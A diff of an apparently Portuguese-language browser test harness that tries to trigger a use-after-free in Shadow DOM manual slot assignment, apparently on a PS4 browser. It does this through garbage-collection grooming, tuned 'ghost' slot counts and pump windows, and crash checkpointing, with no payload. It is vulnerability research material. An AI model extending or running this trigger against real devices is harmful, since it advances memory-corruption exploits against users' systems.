@@ -1,198 +1,431 @@
 <!DOCTYPE html>
+<html lang="pt-BR">
+<head>
 <meta charset="utf-8">
-<title>ManualSlotAssignment UAF — Instrumented V9</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>0bab5af - v10</title>
 <style>
-  body { font: 13px monospace; margin: 12px; }
-  pre  { white-space: pre-wrap; }
-  #stage { position: absolute; left: -9999px; }
+  body { font-family: sans-serif; margin: 12px; }
+  button { font-size: 15px; margin: 4px 0; padding: 8px 10px; display: block; width: 100%; text-align: left; }
+  button:disabled { opacity: 0.5; }
+  pre { background: #eee; padding: 8px; white-space: pre-wrap; font-size: 12px; }
+  #status { color: #a00; font-weight: bold; }
+  #mode { font-weight: bold; }
 </style>
+</head>
 <body>
-<button id="run">RUN INSTRUMENTED TEST V9</button>
-<pre id="log">Ready.</pre>
-<div id="stage"></div>
+<h3>0bab5af - v10: desvios, otherSlot e renderização</h3>
+<p id="mode"></p>
+<p>Um teste por carregamento da página. Depois de cada teste, recarregue a página antes de rodar outro.
+Com <code>#control</code> no endereço, os fantasmas são retidos e nada é coletado.</p>
+<div id="status"></div>
+<div id="buttons"></div>
+<h4>Resultado</h4>
+<pre id="output">Nenhum teste rodado nesta página.</pre>
+<h4>Histórico (salvo neste navegador)</h4>
+<pre id="history"></pre>
 
 <script>
-const $log = document.getElementById('log');
-function log(s) { $log.textContent += s + '\n'; }
+// ------------------------------------------------------------------
+// Modo
+// ------------------------------------------------------------------
+const CONTROL = location.hash === '#control';
+document.getElementById('mode').textContent = CONTROL
+    ? 'Modo atual: CONTROLE (#control). Fantasmas retidos; nada é coletado.'
+    : 'Modo atual: GC (receita do poc.html).';
 
-/* ---------- GC helper: var i para ficar visível dentro de rec() ---------- */
-function jsGc() {
-  function rec(n, seed) {
-    if (n < 1) return {};
-    var t = { i: 'ab' + seed + (seed / 100000) };
-    t += 'foo';
-    return rec(n - 1, seed);
-  }
-  for (var i = 0; i < 10000; i++) rec(10, i);
-}
-function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
-function pressure() {
-  const a = [];
-  for (let i = 0; i < 10000; i++) a.push({ n: i });
-  for (let j = 0; j < 100; j++) a.push(new Float64Array(1024));
-}
-async function fullgc(delay = 120) {
-  jsGc(); pressure();
-  await sleep(delay);
-}
-
-/* ---------- Estado ---------- */
-const ghostRefs = [];
-
-function setup(ghosts, pumps, idx) {
-  const host = document.createElement('div');
-  host.style.cssText =
-    'display:block;position:relative;width:300px;height:35px;';
-  document.getElementById('stage').appendChild(host);
-
-  const shadowRoot = host.attachShadow({
-    mode: 'open',
-    slotAssignment: 'manual'
-  });
-
-  const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-  const otherSlot  = shadowRoot.appendChild(document.createElement('slot'));
-  const childA     = host.appendChild(document.createElement('span'));
-  const childB     = host.appendChild(document.createElement('span'));
-
-  childA.textContent = 'A-' + idx;
-  childB.textContent = 'B-' + idx;
-  targetSlot.assign(childA);
-  otherSlot.assign(childB);
-
-  /* Ghost slots: cada par add+remove = 2 operações reais no m_slots. */
-  for (let i = 0; i < ghosts; ++i) {
-    const g = document.createElement('slot');
-    shadowRoot.appendChild(g);
-    ghostRefs.push(new WeakRef(g));
-    g.remove();
-  }
-
-  return { idx, ghosts, pumps, host, shadowRoot,
-           targetSlot, otherSlot, childA, childB };
-}
-
-function countDead(refs) {
-  let dead = 0;
-  for (const r of refs) if (!r.deref()) dead++;
-  return dead;
-}
-
-/* ---------- Trigger ---------- */
-function trigger(c) {
-  /* Fase 1: aproximar o contador do WeakHashMap do threshold.
-     Cada par add+remove incrementa o contador em 2 (set + remove reais).
-     O sweep de pumps em setup() cobre a faixa [ghosts, 3*ghosts], que
-     contém o ponto onde o próximo op cruza 2*table_size. */
-  for (let i = 0; i < c.pumps; i++) {
-    const s = c.shadowRoot.appendChild(document.createElement('slot'));
-    s.remove();
-  }
-
-  /* Fase 2: assign() é a operação que pode cruzar o limiar DENTRO
-     de slotManualAssignmentDidChange. Timing isolado aqui. */
-  const replacement = document.createElement('span');
-  replacement.textContent = 'repl-' + c.idx;
-  c.host.appendChild(replacement);
-
-  const t0 = performance.now();
-  c.targetSlot.assign(replacement);
-  const assignDt = performance.now() - t0;
-
-  /* Fase 3: consistência pós-trigger — melhor proxy sem ASan. */
-  const after      = c.targetSlot.assignedNodes();
-  const otherAfter = c.otherSlot.assignedNodes();
-  const afterOk    = (after.length === 1 && after[0] === replacement);
-  const otherOk    = (otherAfter.length === 1 && otherAfter[0] === c.childB);
-
-  c.host.remove();
-
-  return {
-    assignDt, afterOk, otherOk,
-    afterLen: after.length, otherLen: otherAfter.length
-  };
-}
-
-/* ---------- Main ---------- */
-async function runTest() {
-  $log.textContent = '';
-  ghostRefs.length = 0;
-  document.getElementById('stage').innerHTML = '';
-
-  if (typeof WeakRef !== 'function' ||
-      !Element.prototype.attachShadow ||
-      !HTMLSlotElement.prototype.assign) {
-    log('ABORT: required APIs unavailable.');
-    return;
-  }
-
-  const tS0 = performance.now();
-  const cases = [];
-  let idx = 0;
-  for (let ghosts = 40; ghosts <= 140; ghosts += 10)
-    for (let pumps = ghosts; pumps <= ghosts * 3; ++pumps)
-      cases.push(setup(ghosts, pumps, idx++));
-  log(`[setup] ${cases.length} cases | ${ghostRefs.length} ghosts | ` +
-      `${(performance.now() - tS0).toFixed(1)}ms`);
-
-  log('[gc]');
-  let allCollected = false;
-  for (let r = 1; r <= 30; ++r) {
-    await fullgc(100);
-    const dead = countDead(ghostRefs);
-    log(`  round ${r}: dead ${dead}/${ghostRefs.length}`);
-    if (dead === ghostRefs.length) { allCollected = true; break; }
-  }
-  log(`[gc] allCollected=${allCollected}`);
-
-  document.body.offsetHeight;
-  log('[layout] forced');
-
-  log('[trigger]');
-  const assignTimes = [];
-  let corrupt = 0, otherCorrupt = 0, thrown = 0;
-
-  for (const c of cases) {
-    try {
-      const r = trigger(c);
-      assignTimes.push(r.assignDt);
-      if (!r.afterOk) {
-        corrupt++;
-        log(`  CORRUPT case=${c.idx} ghosts=${c.ghosts} pumps=${c.pumps} ` +
-            `assignedNodes.length=${r.afterLen} (expected 1)`);
-      }
-      if (!r.otherOk) {
-        otherCorrupt++;
-        log(`  CORRUPT-other case=${c.idx} length=${r.otherLen}`);
-      }
-    } catch (e) {
-      thrown++;
-      log(`  THROW case=${c.idx} ghosts=${c.ghosts} pumps=${c.pumps}: ${e}`);
+// ------------------------------------------------------------------
+// Persistência (identificação de crash: o último caso fica em 'ckpt')
+// ------------------------------------------------------------------
+const store = {
+    get(key, fallback) {
+        try {
+            const raw = localStorage.getItem(key);
+            return raw === null ? fallback : JSON.parse(raw);
+        } catch (e) {
+            return fallback;
+        }
+    },
+    set(key, value) {
+        try { localStorage.setItem(key, JSON.stringify(value)); } catch (e) { }
+    },
+    del(key) {
+        try { localStorage.removeItem(key); } catch (e) { }
     }
-  }
+};
 
-  const sorted = [...assignTimes].sort((a, b) => a - b);
-  const median = sorted[sorted.length >> 1] || 0;
-  const worst  = sorted[sorted.length - 1] || 0;
-  const ratio  = worst / (median || 1);
-
-  log(`[trigger] corrupted=${corrupt} otherCorrupted=${otherCorrupt} thrown=${thrown}`);
-  log(`  assignDt median=${median.toFixed(3)}ms worst=${worst.toFixed(3)}ms ratio=${ratio.toFixed(2)}x`);
-
-  if (corrupt || otherCorrupt || thrown) {
-    log('[RESULT] ANOMALY DETECTED — efeito JS-visível do UAF.');
-  } else if (ratio > 5) {
-    log('[RESULT] Sem corrupção direta, mas outlier de timing em assign() sugere ' +
-        'rehash dentro de slotManualAssignmentDidChange. Confirmar com ASan.');
-  } else {
-    log('[RESULT] Sem anomalia JS-visível. Em build release do PS4 sem ASan, ' +
-        'isso é ESPERADO mesmo com a vulnerabilidade presente.');
-  }
-
-  log('=== COMPLETE ===');
+// ------------------------------------------------------------------
+// gc(): função do usuário, sem alteração
+// ------------------------------------------------------------------
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
 }
 
-document.getElementById('run').onclick = () =>
-  runTest().catch(e => log('FATAL: ' + (e && e.stack || e)));
+// ------------------------------------------------------------------
+// pressure(): receita do poc.html
+// ------------------------------------------------------------------
+function pressure() {
+    var a = [];
+    for (var i = 0; i < 10000; i++) a.push({ n: i });
+    for (var j = 0; j < 100; j++) a.push(new Float64Array(1024));
+    return a.length;
+}
+
+// ------------------------------------------------------------------
+// Utilidades
+// ------------------------------------------------------------------
+const tick = () => new Promise(resolve => setTimeout(resolve, 0));
+const sleep = ms => new Promise(resolve => setTimeout(resolve, ms));
+
+function range(a, b) {
+    const out = [];
+    for (let i = a; i <= b; i++)
+        out.push(i);
+    return out;
+}
+
+// deref() mantém o alvo vivo até o fim do job atual; por isso há await antes de cada gc().
+function countDead(refs) {
+    let n = 0;
+    for (const r of refs)
+        if (r.deref() === undefined)
+            n++;
+    return n;
+}
+
+function median(arr) {
+    if (!arr.length) return 0;
+    const s = arr.slice().sort((a, b) => a - b);
+    return s[s.length >> 1];
+}
+const minOf = arr => (arr.length ? Math.min.apply(null, arr) : 0);
+const maxOf = arr => (arr.length ? Math.max.apply(null, arr) : 0);
+
+// Janelas já reproduzidas com nó repetido, sem renderização extra (v4, v5, v9).
+const WINDOW = {
+    100: [84, 87], 300: [191, 194], 400: [91, 94],
+    600: [917, 920], 800: [717, 720], 1000: [517, 520]
+};
+
+// Eventos esperados em targetSlot por caso.
+//  - controle positivo (nó novo): 1
+//  - #control (nada coletado): 0 em todos os casos
+//  - renderização extra: sem previsão (null), pois a janela pode se deslocar
+//  - caso sem janela conhecida: null
+function expectedT(c) {
+    if (c.kind === 'positive') return 1;
+    if (CONTROL) return 0;
+    if (c.extra !== 0) return null;
+    const w = WINDOW[c.g];
+    if (!w) return null;
+    return (c.p >= w[0] && c.p <= w[1]) ? 1 : 0;
+}
+
+// ------------------------------------------------------------------
+// Construção de um caso
+// extra: número de filhos extras atribuídos ao otherSlot (estado de renderização)
+// ------------------------------------------------------------------
+function setup(g, p, kind, extra, keep, batchRefs) {
+    const host = document.body.appendChild(document.createElement('div'));
+    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+
+    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
+    const otherSlot = shadowRoot.appendChild(document.createElement('slot'));
+    const childA = host.appendChild(document.createElement('span'));
+    const childB = host.appendChild(document.createElement('span'));
+    targetSlot.assign(childA);
+
+    const others = [childB];
+    for (let i = 0; i < extra; i++)
+        others.push(host.appendChild(document.createElement('span')));
+    otherSlot.assign(...others);
+
+    const refs = [];
+    for (let i = 0; i < g; i++) {
+        const ghost = document.createElement('slot');
+        shadowRoot.appendChild(ghost).remove();
+        const r = new WeakRef(ghost);
+        refs.push(r);
+        batchRefs.push(r);
+        if (CONTROL)
+            keep.push(ghost);
+    }
+
+    const c = {
+        kind, g, p, extra, host, targetSlot, otherSlot, childA, childB, others, refs,
+        newSpan: null, tEvents: 0, oEvents: 0, armed: false,
+        deadBefore: 0, deadAfter: 0, problems: [], err: null
+    };
+    targetSlot.addEventListener('slotchange', () => { if (c.armed) c.tEvents++; });
+    otherSlot.addEventListener('slotchange', () => { if (c.armed) c.oEvents++; });
+    return c;
+}
+
+// ------------------------------------------------------------------
+// Disparo: pumps via assignedNodes(); reatribuição.
+// ghost: mesmo nó (qualquer slotchange em targetSlot é espúrio).
+// positive: nó novo (controle do oráculo, esperado 1).
+// ------------------------------------------------------------------
+function trigger(c) {
+    for (let i = 0; i < c.p; i++)
+        c.targetSlot.assignedNodes();
+    if (c.kind === 'positive') {
+        c.newSpan = c.host.appendChild(document.createElement('span'));
+        c.targetSlot.assign(c.newSpan);
+    } else {
+        c.targetSlot.assign(c.childA);
+    }
+}
+
+// Consistência pós-trigger, fora da janela.
+function check(c) {
+    const problems = [];
+    const expectNode = c.kind === 'positive' ? c.newSpan : c.childA;
+    const tn = c.targetSlot.assignedNodes() || [];
+    if (tn.length !== 1 || tn[0] !== expectNode)
+        problems.push('targetNodes=' + tn.length);
+    const on = c.otherSlot.assignedNodes() || [];
+    if (on.length !== c.others.length)
+        problems.push('otherNodes=' + on.length);
+    return problems;
+}
+
+// ------------------------------------------------------------------
+// Coleta: gc() + pressure() + espera, até todos os WeakRefs morrerem
+// ------------------------------------------------------------------
+async function collectGhosts(allRefs, maxRounds) {
+    let rounds = 0;
+    let dead = 0;
+    while (rounds < maxRounds) {
+        await tick();
+        gc();
+        pressure();
+        await sleep(150);
+        rounds++;
+        dead = countDead(allRefs);
+        if (dead === allRefs.length)
+            break;
+    }
+    return { rounds, dead, total: allRefs.length };
+}
+
+// ------------------------------------------------------------------
+// Execução de uma variante
+// ------------------------------------------------------------------
+async function runVariant(v) {
+    const t0 = performance.now();
+    const keep = [];
+    const batchRefs = [];
+    const cases = [];
+
+    for (const g of v.ghostSizes)
+        for (const p of v.pumpsFor(g))
+            cases.push(setup(g, p, 'ghost', v.extra, keep, batchRefs));
+    for (let i = 0; i < 5; i++)
+        cases.push(setup(0, 0, 'positive', v.extra, keep, batchRefs));
+
+    const gcInfo = await collectGhosts(batchRefs, 30);
+    for (const c of cases)
+        c.deadBefore = countDead(c.refs);
+    await tick();
+
+    for (const c of cases)
+        c.armed = true;
+    void document.body.offsetHeight;
+
+    for (const c of cases) {
+        store.set('ckpt', { id: v.id, kind: c.kind, g: c.g, p: c.p, extra: c.extra });
+        try {
+            trigger(c);
+        } catch (e) {
+            c.err = ((e && e.name) || 'Error') + ': ' + ((e && e.message) || String(e));
+        }
+    }
+    await tick();
+
+    for (const c of cases) {
+        c.deadAfter = countDead(c.refs);
+        try {
+            c.problems = check(c);
+        } catch (e) {
+            c.err = c.err || ('check: ' + ((e && e.message) || String(e)));
+        }
+    }
+
+    keep.length = 0;
+    for (const c of cases)
+        c.host.remove();
+
+    const ghost = cases.filter(c => c.kind === 'ghost');
+    const pos = cases.filter(c => c.kind === 'positive');
+    const posOk = pos.filter(c => c.tEvents === 1 && c.oEvents === 0).length;
+    const totT = ghost.reduce((s, c) => s + c.tEvents, 0);
+    const totO = ghost.reduce((s, c) => s + c.oEvents, 0);
+    const dB = ghost.map(c => c.deadBefore);
+    const incomplete = ghost.filter(c => c.deadBefore !== c.g).length;
+
+    // Desvios: exceção, inconsistência, evento em otherSlot, ou targetSlot diferente do esperado.
+    const devs = [];
+    for (const c of cases) {
+        const reasons = [];
+        if (c.err) reasons.push('EXCEÇÃO ' + c.err);
+        if (c.problems.length) reasons.push('CONS ' + c.problems.join('|'));
+        if (c.oEvents !== 0) reasons.push('otherSlot=' + c.oEvents);
+        const exp = expectedT(c);
+        if (exp !== null && c.tEvents !== exp)
+            reasons.push(`targetSlot=${c.tEvents} (esperado ${exp})`);
+        if (reasons.length)
+            devs.push({ c, reasons });
+    }
+
+    // Eventos em configurações sem previsão (renderização extra ou p fora das janelas conhecidas).
+    const novos = ghost.filter(c => expectedT(c) === null && c.tEvents > 0);
+
+    const byG = new Map();
+    for (const c of ghost) {
+        if (c.tEvents > 0) {
+            if (!byG.has(c.g)) byG.set(c.g, []);
+            byG.get(c.g).push(c.p);
+        }
+    }
+    const evLines = [...byG].map(([g, ps]) => `  g=${g}: p=${ps.join(',')}`);
+
+    const expCases = ghost.filter(c => expectedT(c) === 1);
+    const expHit = expCases.filter(c => c.tEvents === 1).length;
+
+    let veredito;
+    if (posOk !== pos.length)
+        veredito = 'INVÁLIDO: o controle positivo (nó novo) falhou; o oráculo não está confiável nesta execução.';
+    else if (CONTROL)
+        veredito = devs.length
+            ? 'CONTROLE COM DESVIO: há sinal sem coleta; revisar a harness antes de interpretar.'
+            : 'Controle sem coleta: nenhum desvio (esperado).';
+    else if (devs.length)
+        veredito = 'DESVIO em relação ao previsto: ver lista. Pode indicar reutilização da memória liberada ou mudança de estado.';
+    else if (expCases.length)
+        veredito = 'Sem desvio em relação ao previsto.';
+    else
+        veredito = 'Sem previsão para esta configuração: ver eventos por p.';
+
+    return [
+        `Teste: ${v.label}`,
+        `Modo: ${CONTROL ? 'CONTROLE (sem coleta)' : 'GC (receita do poc.html)'}`,
+        `Renderização extra (filhos em otherSlot): ${v.extra}`,
+        `Casos: ${cases.length} (fantasmas: ${ghost.length}); tempo: ${Math.round(performance.now() - t0)} ms`,
+        `GC: rodadas=${gcInfo.rounds}; fantasmas mortos=${gcInfo.dead}/${gcInfo.total}; casos incompletos=${incomplete}`,
+        `Mortos antes do trigger (min/med/max): ${minOf(dB)}/${median(dB)}/${maxOf(dB)}`,
+        `Controle positivo (nó novo: target=1, other=0): ${posOk}/${pos.length}`,
+        `Eventos em targetSlot: ${totT}; em otherSlot: ${totO}`,
+        `Janelas previstas reproduzidas: ${expHit}/${expCases.length}`,
+        'Eventos por p (g: p):',
+        ...(evLines.length ? evLines : ['  nenhum']),
+        `Desvios: ${devs.length}`,
+        ...devs.slice(0, 60).map(d =>
+            `  g=${d.c.g} p=${d.c.p} ${d.c.kind} extra=${d.c.extra} ` +
+            `mortos=${d.c.deadBefore}->${d.c.deadAfter}: ${d.reasons.join('; ')}`),
+        `Eventos em configurações sem previsão: ${novos.length}`,
+        `Veredito: ${veredito}`
+    ].join('\n');
+}
+
+// ------------------------------------------------------------------
+// Variantes
+// ------------------------------------------------------------------
+const VARIANTS = [
+    { id: 'w100', label: '1. g=100, p=80..90 (janela: 84..87), extra=0',
+      ghostSizes: [100], pumpsFor: () => range(80, 90), extra: 0 },
+    { id: 'w300', label: '2. g=300, p=180..200 (janela: 191..194), extra=0',
+      ghostSizes: [300], pumpsFor: () => range(180, 200), extra: 0 },
+    { id: 'w600', label: '3. g=600, p=905..930 (janela: 917..920), extra=0',
+      ghostSizes: [600], pumpsFor: () => range(905, 930), extra: 0 },
+    { id: 'map100', label: '4. g=100, p=60..140 (mapa amplo), extra=0',
+      ghostSizes: [100], pumpsFor: () => range(60, 140), extra: 0 },
+    { id: 'rend100', label: '5. g=100, p=60..140, extra=32 (renderização)',
+      ghostSizes: [100], pumpsFor: () => range(60, 140), extra: 32 },
+    { id: 'rend300', label: '6. g=300, p=150..230, extra=32 (renderização)',
+      ghostSizes: [300], pumpsFor: () => range(150, 230), extra: 32 },
+];
+
+// ------------------------------------------------------------------
+// Interface
+// ------------------------------------------------------------------
+let usedThisLoad = false;
+
+function render() {
+    const box = document.getElementById('buttons');
+    box.replaceChildren();
+    for (const v of VARIANTS) {
+        const b = document.createElement('button');
+        b.textContent = v.label;
+        b.disabled = usedThisLoad;
+        b.onclick = () => runSelected(v);
+        box.appendChild(b);
+    }
+}
+
+function showHistory() {
+    const h = store.get('history', []);
+    document.getElementById('history').textContent = h.length
+        ? h.map(e => `[${e.at}] ${e.id}\n${e.text}`).join('\n\n----\n\n')
+        : '(vazio)';
+}
+
+async function runSelected(v) {
+    usedThisLoad = true;
+    render();
+    const runId = v.id + (CONTROL ? ' #control' : '');
+    store.set('run', { id: runId, label: v.label, startedAt: new Date().toISOString() });
+    store.del('ckpt');
+    const out = document.getElementById('output');
+    out.textContent = `Rodando: ${v.label} ...`;
+    await tick();
+
+    let text;
+    try {
+        text = await runVariant(v);
+    } catch (e) {
+        text = `Teste: ${v.label}\nErro JS: ${e && e.message}`;
+    }
+
+    store.del('run');
+    store.del('ckpt');
+    const history = store.get('history', []);
+    history.push({ id: runId, at: new Date().toISOString(), text });
+    store.set('history', history.slice(-20));
+    out.textContent = text + '\n\nRecarregue a página para rodar outro teste.';
+    showHistory();
+}
+
+// ------------------------------------------------------------------
+// Carregamento: se a página morreu durante um teste, registra o último caso iniciado.
+// ------------------------------------------------------------------
+const pending = store.get('run', null);
+if (pending) {
+    const last = store.get('ckpt', null);
+    const lastText = last ? JSON.stringify(last) : '(nenhum)';
+    const h = store.get('history', []);
+    h.push({
+        id: pending.id,
+        at: pending.startedAt,
+        text: `Teste: ${pending.label}\nNÃO TERMINOU: provável crash, travamento ou falta de memória.\nÚltimo caso iniciado: ${lastText}`
+    });
+    store.set('history', h.slice(-20));
+    store.del('run');
+    store.del('ckpt');
+    document.getElementById('status').textContent =
+        `Atenção: o teste "${pending.label}" não terminou. Último caso iniciado: ${lastText}`;
+}
+
+render();
+showHistory();
 </script>
 </body>
+</html>
